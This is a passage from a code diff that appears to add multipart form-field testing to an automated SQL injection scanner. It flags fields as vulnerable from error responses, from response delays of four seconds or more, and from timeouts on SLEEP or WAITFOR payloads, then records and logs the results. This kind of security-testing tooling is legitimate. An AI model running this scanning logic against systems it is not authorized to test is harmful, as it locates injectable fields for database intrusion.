+                            logger.info(f"Multipart field SQLi! {url} field={field_name} dbms={dbms}")
+                            results.append(result)
+                            return results
+
+                        if baseline_time > 0 and elapsed >= baseline_time + 4.0:
+                            result = SQLiResult(
+                                url=url,
+                                parameter=f"multipart:{field_name}",
+                                vulnerable=True,
+                                injection_type="time",
+                                dbms="",
+                                technique="multipart_field_time",
+                                payload_used=effective_payload,
+                                confidence=0.65,
+                                injection_point="post",
+                            )
+                            logger.info(f"Multipart field SQLi (time)! {url} field={field_name} delay={elapsed:.2f}s")
+                            results.append(result)
+
+                    except asyncio.TimeoutError:
+                        if "SLEEP" in payload.upper() or "WAITFOR" in payload.upper():
+                            result = SQLiResult(
+                                url=url,
+                                parameter=f"multipart:{field_name}",
+                                vulnerable=True,
+                                injection_type="time",
+                                dbms="",
+                                technique="multipart_field_time_timeout",
+                                payload_used=payload,
+                                confidence=0.50,
+                                injection_point="post",
+                            )
+                            results.append(result)
+                    except Exception as e:
+                        logger.debug(f"Multipart field injection error: {e}")
+                        continue
+
+                    if results:
+                        break  # Found for this field
+                if results:
+                    break  # Found, stop field iteration
+
+        except Exception as e:
+            logger.error(f"Multipart injection scan error for {url}: {e}")
+
+        return results
